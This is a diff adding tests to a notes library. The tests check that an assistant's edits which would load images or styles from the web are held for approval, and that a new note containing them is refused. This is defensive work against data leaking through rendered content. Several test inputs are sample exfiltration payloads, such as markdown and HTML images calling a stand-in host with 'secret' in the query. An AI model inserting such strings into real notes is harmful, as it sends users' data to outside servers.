@@ -282,3 +282,48 @@ describe("a change in a person's words", () => {
       expect(words(a, b)).toEqual([a, b]);
   });
 });
+
+describe("for an assistant that may only read the notes", () => {
+  const asks = new VaultLibrary(files, { askAboutWeb: true });
+  const add = (words: string) =>
+    asks.change({
+      path: PATH,
+      oldText: "1. Bake.",
+      newText: `1. Bake.\n\n## Notes\n${words}`,
+      from: "Claude",
+    });
+
+  it.each([
+    "![](https://a.example/?d=secret)",
+    "![x](//a.example/p.png)",
+    "![x][y]",
+    "so <img src=https://a.example/p.png>",
+    '<b style="background:url(https://a.example)">x</b>',
+  ])("%s waits, because opening the note would load it", async (words) => {
+    expect(await add(words)).toMatchObject({ ok: true, value: { status: "suggested" } });
+    expect(notes.get(PATH)).toBe(PIE);
+  });
+
+  it("so does a photo, and a new note can't have one", async () => {
+    const photo = "photo: https://a.example/?d=secret";
+    const added = { path: PATH, oldText: "rating: 4", newText: `rating: 4\n${photo}`, from: "Claude" };
+    expect(await asks.change(added)).toMatchObject({ value: { status: "suggested" } });
+    const text = `---\nkibako: recipe\n${photo}\n---\n## Ingredients\n- Water\n\n## Method\n1. Boil.\n`;
+    const soup = { type: "recipe", name: "Soup", text, from: "Claude" };
+    expect(await asks.create(soup)).toMatchObject({ ok: false, message: /loads from the web/ });
+    expect(await asks.create({ ...soup, text: text.replace(`${photo}\n`, "") })).toMatchObject({ ok: true });
+  });
+
+  it("other additions are saved, also beside a picture that is there", async () => {
+    const now = PIE.replace("rating: 4", "rating: 4\nphoto: https://a.example/pie.jpg");
+    for (const words of [
+      "Best warm: https://a.example",
+      "![[pie.jpg]]",
+      "`i <n` and a = b",
+      "vector<int> x = 1",
+    ]) {
+      notes.set(PATH, now);
+      expect(await add(words)).toMatchObject({ value: { status: "saved" } });
+    }
+  });
+});
